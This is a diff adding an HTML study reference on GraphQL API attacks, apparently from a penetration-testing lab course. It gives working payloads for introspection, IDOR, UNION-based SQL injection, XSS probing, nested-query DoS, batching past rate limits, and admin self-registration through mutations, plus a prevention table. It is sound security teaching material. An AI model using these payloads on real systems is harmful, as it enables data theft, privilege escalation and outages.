@@ -1,0 +1,247 @@
+<!DOCTYPE html><html><head><meta charset='UTF-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>GraphQL Attacks</title><style>
+:root{--bg:#0a0e14;--panel:#111722;--panel2:#141b26;--border:#22303f;--green:#9fef00;--green-dim:#5c7a17;--white:#e6edf3;--grey:#8b95a1;--red:#ff5c5c;--orange:#ffb454;--blue:#58a6ff;}
+*{box-sizing:border-box;}body{background:var(--bg);color:var(--white);margin:0;padding:0;font-family:'Segoe UI',Arial,sans-serif;line-height:1.65;}
+.page{max-width:960px;margin:0 auto;padding:40px 28px 80px;}
+h1,h2,h3{font-family:'Consolas','Menlo',monospace;color:var(--white);}
+code{font-family:'Consolas','Menlo',monospace;background:#1a2230;color:var(--green);padding:1px 5px;border-radius:3px;font-size:.91em;}
+.cover{text-align:center;padding:80px 20px 50px;border-bottom:2px solid var(--green);margin-bottom:10px;}
+.cover-badge{display:inline-block;color:var(--bg);background:var(--green);font-family:'Consolas',monospace;font-weight:bold;padding:6px 16px;border-radius:3px;letter-spacing:2px;font-size:13px;}
+.cover-title{font-size:32px;margin:22px 0 12px;}.cover-sub{color:var(--grey);font-size:15px;margin-bottom:30px;}
+.cover-meta div{border-left:3px solid var(--green-dim);padding:5px 13px;font-size:13.5px;max-width:620px;margin:10px auto;}
+.toc{padding:28px 0 8px;}.toc h2{color:var(--green);font-size:13px;letter-spacing:3px;text-transform:uppercase;border-bottom:1px solid var(--border);padding-bottom:9px;}
+.toc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:13px;}
+.toc-item{display:flex;align-items:center;gap:10px;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:10px 13px;text-decoration:none;color:var(--white);font-size:13.5px;}
+.toc-num{color:var(--green);font-family:'Consolas',monospace;font-weight:bold;font-size:12px;}
+.module{padding:36px 0;border-top:1px solid var(--border);}
+.module h2{font-size:20px;display:flex;align-items:center;gap:12px;margin-bottom:14px;}
+.tag{background:var(--green);color:var(--bg);font-size:12px;padding:3px 9px;border-radius:4px;font-weight:bold;}
+.module h3{color:var(--green);font-size:15px;margin-top:22px;border-left:3px solid var(--green);padding-left:9px;}
+p{color:#c8d1dc;font-size:15px;}
+pre.code{background:#0d1117;border:1px solid var(--border);border-left:3px solid var(--green);border-radius:6px;padding:11px 14px;overflow-x:auto;white-space:pre-wrap;word-wrap:break-word;margin:9px 0;}
+pre.code code{background:none;padding:0;color:var(--white);font-size:13px;}
+pre.code .usr{color:var(--green);} pre.code .path{color:var(--blue);} pre.code .dollar{color:var(--grey);}
+.code-label{color:var(--blue);font-size:10px;letter-spacing:1px;text-transform:uppercase;margin:11px 0 -4px 0;font-family:'Consolas',monospace;}
+pre.output{background:#0a0e14;border:1px solid var(--border);border-radius:6px;padding:11px 14px;white-space:pre-wrap;word-wrap:break-word;margin:5px 0 12px;color:#9fb0c3;font-size:12.5px;}
+.opts{width:100%;border-collapse:collapse;margin:9px 0 15px;font-size:13px;}
+.opts th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.opts td{padding:8px 9px;border-bottom:1px solid #1a2230;color:#c8d1dc;vertical-align:top;}
+.opts td.flag{font-family:'Consolas',monospace;color:var(--green);white-space:nowrap;font-weight:bold;}
+.cheat{width:100%;border-collapse:collapse;margin:12px 0;font-size:12px;}
+.cheat th{text-align:left;color:var(--green);font-family:'Consolas',monospace;font-size:11px;text-transform:uppercase;border-bottom:1px solid var(--border);padding:7px 9px;}
+.cheat td{padding:6px 9px;border-bottom:1px solid #1a2230;vertical-align:top;}
+.callout{display:flex;gap:10px;background:var(--panel2);border-radius:6px;padding:10px 14px;margin:12px 0;font-size:13.5px;color:#c8d1dc;border-left:3px solid var(--grey);}
+.callout.tip{border-left-color:var(--green);} .callout.warn{border-left-color:var(--orange);} .callout.note{border-left-color:var(--blue);}
+.diagram{margin:14px 0;border-radius:10px;overflow:hidden;box-shadow:0 0 0 1px var(--border);}
+.diagram svg{display:block;width:100%;height:auto;}
+footer{text-align:center;padding:28px 20px;color:var(--grey);font-size:12px;border-top:1px solid var(--border);font-family:'Consolas',monospace;}
+@media print{body{background:#0a0e14!important;-webkit-print-color-adjust:exact;print-color-adjust:exact;}}
+@media (max-width:700px){.toc-grid{grid-template-columns:1fr;}}
+</style>
+<body><div class='page'><section class="cover">
+<div class="cover-badge">WEB &middot; API SECURITY</div>
+<h1 class="cover-title">GRAPHQL ATTACKS</h1>
+<p class="cover-sub">Introspection &middot; IDOR &middot; Injection &middot; DoS &amp; Batching &middot; Mutations</p>
+<div class="cover-meta">
+<div><span>Focus</span>Attacking GraphQL APIs end to end -- from schema enumeration to RCE-adjacent privilege escalation</div>
+</div></section><section class="toc"><h2>Contents</h2><div class="toc-grid">
+<a class="toc-item" href="#s01"><span class="toc-num">01</span><span>Introduction to GraphQL</span></a>
+<a class="toc-item" href="#s02"><span class="toc-num">02</span><span>Information Disclosure &amp; Introspection</span></a>
+<a class="toc-item" href="#s03"><span class="toc-num">03</span><span>IDOR</span></a>
+<a class="toc-item" href="#s04"><span class="toc-num">04</span><span>Injection Attacks</span></a>
+<a class="toc-item" href="#s05"><span class="toc-num">05</span><span>DoS &amp; Batching</span></a>
+<a class="toc-item" href="#s06"><span class="toc-num">06</span><span>Mutations</span></a>
+<a class="toc-item" href="#s07"><span class="toc-num">07</span><span>Tools &amp; Prevention</span></a>
+<a class="toc-item" href="#s08"><span class="toc-num">08</span><span>Cheat Sheet</span></a>
+</div></section><section class="module" id="s01"><h2><span class="tag">01</span> Introduction to GraphQL</h2>
+<p>GraphQL is a query language for APIs, typically served on a single endpoint (<code>/graphql</code>, <code>/api/graphql</code>) that handles every read, create, update, and delete operation -- unlike REST, which spreads these across many endpoints.</p>
+<div class="code-label">Basic query -- select fields of an object type</div>
+<pre class="code"><code>{
+  users {
+    id
+    username
+    role
+  }
+}</code></pre>
+<div class="code-label">Response mirrors the query's shape</div>
+<pre class="output">{
+  "data": {
+    "users": [
+      { "id": 1, "username": "htb-stdnt", "role": "user" },
+      { "id": 2, "username": "admin", "role": "admin" }
+    ]
+  }
+}</pre>
+<div class="code-label">Queries support arguments (filter) and sub-querying (follow a relation)</div>
+<pre class="code"><code>{
+  posts {
+    title
+    author {
+      username
+      role
+    }
+  }
+}</code></pre>
+<div class="callout note"><span class="callout-icon">&#8505;</span><div>Just like REST, GraphQL can read, create, update, or delete data -- reads are <b>queries</b>, writes are <b>mutations</b> (covered in section 06).</div></div>
+</section><section class="module" id="s02"><h2><span class="tag">02</span> Information Disclosure &amp; Introspection</h2>
+<p>Thorough enumeration is the first step against any GraphQL target -- identify the engine, then use introspection to dump the entire schema.</p>
+<h3>Fingerprinting the engine</h3>
+<div class="code-label">graphw00f sends malformed queries and fingerprints the backend from its error behavior</div>
+<pre class="code"><code><span class="usr">waell@htb</span><span class="path">[/htb]</span><span class="dollar">$</span> python3 main.py -d -f -t http://172.17.0.2
+
+[*] Checking http://172.17.0.2/graphql
+[!] Found GraphQL at http://172.17.0.2/graphql
+[*] Discovered GraphQL Engine: (Graphene)
+[!] Attack Surface Matrix: github.com/nicholasaleks/graphql-threat-matrix</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>If the endpoint serves a GraphiQL/Playground IDE directly in the browser, use it -- query construction is far easier there than fighting JSON syntax in Burp.</div></div>
+<h3>Introspection queries</h3>
+<div class="code-label">List every type the schema defines</div>
+<pre class="code"><code>{
+  __schema {
+    types {
+      name
+    }
+  }
+}</code></pre>
+<div class="code-label">List all fields of a specific type -- look for sensitive fields like password</div>
+<pre class="code"><code>{
+  __type(name: "UserObject") {
+    name
+    fields {
+      name
+      type { name kind }
+    }
+  }
+}</code></pre>
+<div class="code-label">List every query and mutation the backend supports</div>
+<pre class="code"><code>{
+  __schema {
+    queryType { fields { name } }
+    mutationType { name fields { name args { name type { name } } } }
+  }
+}</code></pre>
+<div class="callout tip"><span class="callout-icon">&#10022;</span><div>Run the full canonical introspection query (dumps types, fields, args, directives in one shot -- search "GraphQL introspection query") and paste the result into <b>GraphQL-Voyager</b> to visualize the schema and spot type relationships at a glance.</div></div>
+</section><section class="module" id="s03"><h2><span class="tag">03</span> IDOR</h2>
+<p>Like REST APIs, broken authorization -- especially Insecure Direct Object Reference -- is one of the most common GraphQL bugs.</p>
+<div class="code-label">Baseline -- the app queries the logged-in user's own data</div>
+<pre class="code"><code>{ user(username: "htb-stdnt") { id username msg role } }</code></pre>
+<div class="code-label">Swap the argument -- if it succeeds, authorization is missing</div>
+<pre class="code"><code>{ user(username: "test") { id username msg role } }</code></pre>
+<div class="code-label">Combine with introspection -- add a field you weren't meant to see</div>
+<pre class="code"><code>{ user(username: "test") { username password } }</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Introspection tells you <i>which</i> fields exist (e.g. a raw <code>password</code> field on <code>UserObject</code>) -- IDOR is what lets you actually pull them for an account that isn't yours.</div></div>
+</section><section class="module" id="s04"><h2><span class="tag">04</span> Injection Attacks</h2>
+<p>GraphQL is just a query language in front of a backend -- usually a SQL database -- so classic injection classes still apply wherever an argument reaches a query unsanitized.</p>
+<h3>SQL Injection</h3>
+<div class="code-label">Find required arguments -- the error message names them</div>
+<pre class="output">"postByAuthor" argument "author" of type "String" is required but not provided</pre>
+<div class="code-label">Confirm with a comment payload (silently breaks the query) then a bare quote (throws a SQL error)</div>
+<pre class="code"><code>{ user(username: "htb-stdnt'") { uuid username role } }</code></pre>
+<div class="code-label">UNION-based exfil -- column count must match the object's field count; GROUP_CONCAT pulls multiple rows at once</div>
+<pre class="code"><code>{ user(username: "x' UNION SELECT 1,2,GROUP_CONCAT(table_name),4,5,6 FROM information_schema.tables WHERE table_schema=database()-- -") { username } }</code></pre>
+<table class='opts'><thead><tr><th>Step</th><th>Detail</th></tr></thead><tbody>
+<tr><td class='flag'>1. Identify args</td><td>Send the query bare -- the error names the required argument</td></tr>
+<tr><td class='flag'>2. Confirm injection</td><td><code>'</code> throws a SQL error, <code>admin --</code> silently breaks the query</td></tr>
+<tr><td class='flag'>3. Count columns</td><td>Match the UNION column count to the object's field count via introspection / GraphQL-Voyager</td></tr>
+<tr><td class='flag'>4. Exfiltrate</td><td>GROUP_CONCAT across <code>information_schema.tables</code>, then columns, then data</td></tr>
+</tbody></table>
+<h3>Cross-Site Scripting (XSS)</h3>
+<p>Check whether an invalid-type argument is reflected unsanitized in the GraphQL error message -- e.g. a string where an <code>Int</code> is expected:</p>
+<pre class="code"><code>{ post(id: "&lt;script&gt;alert(1)&lt;/script&gt;") { id title } }</code></pre>
+<div class="callout note"><span class="callout-icon">&#8505;</span><div>A reflected payload in a raw GraphQL error (seen in a proxy) is often not reachable through the frontend's own error handling -- confirm the payload actually fires in the rendered page before calling it exploitable.</div></div>
+</section><section class="module" id="s05"><h2><span class="tag">05</span> Denial-of-Service &amp; Batching</h2>
+<h3>Nested-query DoS</h3>
+<p>A circular type relationship (e.g. <code>post -&gt; author -&gt; posts -&gt; author ...</code>) lets you build a query whose response size grows exponentially with each level of nesting:</p>
+<pre class="code"><code>{
+  posts {
+    author {
+      posts {
+        edges {
+          node {
+            author {
+              username
+            }
+          }
+        }
+      }
+    }
+  }
+}</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Nest this nine or ten levels deep and it can crash the GraphQL service outright ("Aw, Snap!") -- a serious availability risk if depth limiting isn't enforced.</div></div>
+<h3>Batching attacks</h3>
+<p>Batching lets a single HTTP request carry multiple independent queries as a JSON array:</p>
+<pre class="code"><code>[
+  {"query":"{user(username: \"admin\") {uuid}}"},
+  {"query":"{post(id: 1) {title}}"}
+]</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>Batching isn't a vulnerability by itself, but if login runs over GraphQL it can turn a 5 req/s rate limit into effectively 5000 guesses/s -- the limit counts HTTP requests, not the queries packed inside each one.</div></div>
+</section><section class="module" id="s06"><h2><span class="tag">06</span> Mutations &amp; Privilege Escalation</h2>
+<p>Mutations are GraphQL's write operations -- create, update, delete. Enumerate them with introspection exactly like queries:</p>
+<div class="code-label">Enumerate mutations and their argument types</div>
+<pre class="code"><code>query {
+  __schema {
+    mutationType {
+      name
+      fields { name args { name type { name } } }
+    }
+  }
+}</code></pre>
+<div class="code-label">Enumerate an input object's fields (e.g. RegisterUserInput)</div>
+<pre class="code"><code>{
+  __type(name: "RegisterUserInput") {
+    name
+    inputFields { name description defaultValue }
+  }
+}</code></pre>
+<div class="code-label">Register a normal user (password is an MD5 hash the backend expects)</div>
+<pre class="code"><code>mutation {
+  registerUser(input: {username: "vautia", password: "5f4dcc3b5aa765d61d8327deb882cf99", role: "user", msg: "newUser"}) {
+    user { username password msg role }
+  }
+}</code></pre>
+<div class="code-label">If the input accepts a privileged field like "role", abuse it directly</div>
+<pre class="code"><code>mutation {
+  registerUser(input: {username: "vautiaAdmin", password: "5f4dcc3b5aa765d61d8327deb882cf99", role: "admin", msg: "Hacked!"}) {
+    user { username password msg role }
+  }
+}</code></pre>
+<div class="callout warn"><span class="callout-icon">&#9888;</span><div>If the mutation reflects <code>role: "admin"</code> back without error, you've just self-registered an admin account -- log in and confirm access to the admin-only area.</div></div>
+</section><section class="module" id="s07"><h2><span class="tag">07</span> Tools &amp; Prevention</h2>
+<h3>Tools of the trade</h3>
+<table class='opts'><thead><tr><th>Tool</th><th>Use</th></tr></thead><tbody>
+<tr><td class='flag'>graphw00f</td><td>Fingerprints the GraphQL engine in use</td></tr>
+<tr><td class='flag'>GraphQL-Voyager</td><td>Visualizes a dumped schema's types, fields, and relationships</td></tr>
+<tr><td class='flag'>graphql-cop</td><td>Automated audit: introspection, batching, alias/field/directive overloading, exposed IDE, CSRF-prone GET queries</td></tr>
+<tr><td class='flag'>InQL (Burp extension)</td><td>GraphQL-aware Proxy/Repeater tabs + auto-generates queries/mutations from introspection</td></tr>
+</tbody></table>
+<div class="code-label">graphql-cop basic run</div>
+<pre class="code"><code><span class="usr">waell@htb</span><span class="path">[/htb]</span><span class="dollar">$</span> python3 graphql-cop.py -t http://172.17.0.2/graphql
+
+[HIGH] Introspection - Introspection Query Enabled
+[HIGH] Array-based Query Batching - Batch queries allowed with 10+ simultaneous queries
+[MEDIUM] GET Method Query Support - Possible CSRF</code></pre>
+<h3>Prevention</h3>
+<table class='opts'><thead><tr><th>Control</th><th>Detail</th></tr></thead><tbody>
+<tr><td class='flag'>Disable introspection in production</td><td>Or at minimum strip sensitive fields from the schema</td></tr>
+<tr><td class='flag'>Generic error messages</td><td>Never leak raw SQL errors or required-argument names</td></tr>
+<tr><td class='flag'>Allowlist input validation</td><td>Treat every argument as untrusted; prefer allowlists over denylists</td></tr>
+<tr><td class='flag'>Query depth / cost limits</td><td>Stop circular-reference DoS before it reaches the backend</td></tr>
+<tr><td class='flag'>Disable or restrict batching</td><td>If required, cap depth/size per batched query and rate-limit the endpoint itself</td></tr>
+<tr><td class='flag'>Authorization on every resolver</td><td>Check access on each query AND mutation -- never rely on the frontend alone</td></tr>
+<tr><td class='flag'>Authenticate before the endpoint</td><td>Gate /graphql behind login wherever the use case allows it</td></tr>
+</tbody></table>
+</section><section class="module" id="s08"><h2><span class="tag">08</span> Cheat Sheet</h2>
+<table class='cheat'><thead><tr><th>What</th><th>Payload</th></tr></thead><tbody>
+<tr><td>Fingerprint engine</td><td><code>python3 main.py -d -f -t http://TARGET</code> (graphw00f)</td></tr>
+<tr><td>List all types</td><td><code>{ __schema { types { name } } }</code></td></tr>
+<tr><td>List fields of a type</td><td><code>{ __type(name: "UserObject") { fields { name type { name kind } } } }</code></td></tr>
+<tr><td>List queries / mutations</td><td><code>{ __schema { queryType { fields { name } } mutationType { name fields { name } } } }</code></td></tr>
+<tr><td>IDOR -- swap argument</td><td><code>{ user(username: "test") { username password } }</code></td></tr>
+<tr><td>SQLi -- confirm</td><td><code>{ user(username: "htb-stdnt'") { uuid username role } }</code></td></tr>
+<tr><td>SQLi -- UNION exfil</td><td><code>{ user(username: "x' UNION SELECT 1,2,GROUP_CONCAT(table_name),4,5,6 FROM information_schema.tables WHERE table_schema=database()-- -") { username } }</code></td></tr>
+<tr><td>Nested-query DoS</td><td><code>{ posts { author { posts { edges { node { author { username } } } } } } }</code></td></tr>
+<tr><td>Batching (rate-limit bypass)</td><td><code>[{"query":"{user(username:\"admin\"){uuid}}"},{"query":"{post(id:1){title}}"}]</code></td></tr>
+<tr><td>Enumerate mutation input</td><td><code>{ __type(name: "RegisterUserInput") { inputFields { name description defaultValue } } }</code></td></tr>
+<tr><td>Privilege escalation mutation</td><td><code>mutation { registerUser(input: {username:"pwn",password:"...",role:"admin"}) { user { role } } }</code></td></tr>
+<tr><td>Automated audit</td><td><code>python3 graphql-cop.py -t http://TARGET/graphql</code></td></tr>
+</tbody></table>
+</section><footer>GraphQL Attacks &middot; Introspection / IDOR / Injection / DoS &amp; Batching / Mutations &middot; Personal study reference</footer></div></body></html>
